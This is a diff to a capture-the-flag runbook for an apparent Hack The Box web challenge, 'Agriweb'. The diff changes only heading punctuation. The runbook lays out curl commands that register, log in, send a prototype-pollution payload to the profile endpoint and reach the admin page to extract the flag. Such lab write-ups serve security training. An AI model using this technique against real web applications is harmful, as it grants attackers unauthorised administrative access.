@@ -1,4 +1,4 @@
-# Agriweb — Operational Runbook
+# Agriweb :  Operational Runbook
 
 ## Challenge Metadata
 | Field | Value |
@@ -27,14 +27,14 @@ The `deepMerge` function in `routes/profile.js` recursively merges user-supplied
 
 ## Exploitation Steps
 
-### Step 1 — Register an account
+### Step 1 :  Register an account
 ```bash
 curl -X POST http://154.57.164.78:31005/challenge/api/register \
   -H 'Content-Type: application/json' \
   -d '{"username":"operator","email":"operator@test.com","password":"Operator123"}'
 ```
 
-### Step 2 — Log in and capture the session cookie
+### Step 2 :  Log in and capture the session cookie
 ```bash
 curl -c cookies.txt -X POST http://154.57.164.78:31005/challenge/api/login \
   -H 'Content-Type: application/json' \
@@ -42,7 +42,7 @@ curl -c cookies.txt -X POST http://154.57.164.78:31005/challenge/api/login \
 ```
 Extract the `auth_token` cookie from the response headers / cookie jar.
 
-### Step 3 — Pollute the prototype
+### Step 3 :  Pollute the prototype
 ```bash
 curl -b cookies.txt -X POST http://154.57.164.78:31005/challenge/api/profile \
   -H 'Content-Type: application/json' \
@@ -50,13 +50,13 @@ curl -b cookies.txt -X POST http://154.57.164.78:31005/challenge/api/profile \
 ```
 Response: `{"success":true,"message":"Profile updated successfully",...}`
 
-### Step 4 — Access the admin dashboard
+### Step 4 :  Access the admin dashboard
 ```bash
 curl -b cookies.txt http://154.57.164.78:31005/challenge/admin
 ```
 The `isAdmin` middleware resolves `req.user.isAdmin` through the polluted `Object.prototype`, granting access. The admin page renders the flag.
 
-### Step 5 — Retrieve the flag
+### Step 5 :  Retrieve the flag
 Grep the admin page body for `HTB{...}`:
 ```bash
 curl -s -b cookies.txt http://154.57.164.78:31005/challenge/admin | grep -oE 'HTB\{[^}]+\}'
